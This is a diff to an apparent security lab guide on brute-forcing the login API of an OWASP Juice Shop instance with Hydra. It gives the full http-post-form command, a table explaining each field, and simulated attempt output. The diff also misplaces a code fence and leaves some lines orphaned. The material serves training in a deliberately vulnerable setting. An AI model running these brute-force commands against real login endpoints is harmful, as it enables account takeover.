@@ -210,13 +210,25 @@ hydra -L ~/wordlists/usernames.txt -p Test@123 <VM1-Private-IP> -s 3000 http-pos
 ```bash
 hydra -l basil@juice-sh.op -P ~/wordlists/passwords.txt <VM1-Private-IP> -s 3000 http-post-form "/rest/user/login:{\"email\":\"^USER^\",\"password\":\"^PASS^\"}:F=Invalid email or password:H=Content-Type: application/json" -V
 ```
-**Purpose:** Test one known username (`basil@juice-sh.op`) against the full password list.
-**Expected Output (simulated):**
+```
+**Purpose:** Break down the module string Hydra uses to test Juice Shop's login API.
+ 
+| Part | Value | Meaning |
+|---|---|---|
+| Module | `http-post-form` | Tells Hydra to send a POST request to test a login form/API |
+| 1st field | `/rest/user/login` | The URL path the login request is sent to |
+| 2nd field | `{"email":"^USER^","password":"^PASS^"}` | Request body (JSON). `^USER^` and `^PASS^` are placeholders Hydra replaces with each entry from the wordlists |
+| 3rd field | `F=Invalid email or password` | Failure condition — if this text appears in the response, Hydra marks that attempt as wrong |
+| 4th field | `H=Content-Type: application/json` | Extra HTTP header so the server reads the body as JSON |
+| `-V` (outside the string) | Verbose mode | Shows every attempt live in the terminal instead of only the final result |
+ 
+**Expected Output (simulated, verbose):**
 ```
 [ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "admin123"
 [ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "password1"
-[ATTEMPT] target 172.31.x.x - login "basil@juice-sh.op" - pass "Summer2024!"
 ```
+**Purpose:** Test one known username (`basil@juice-sh.op`) against the full password list.
+**Expected Output (simulated):**
  
 ---
  
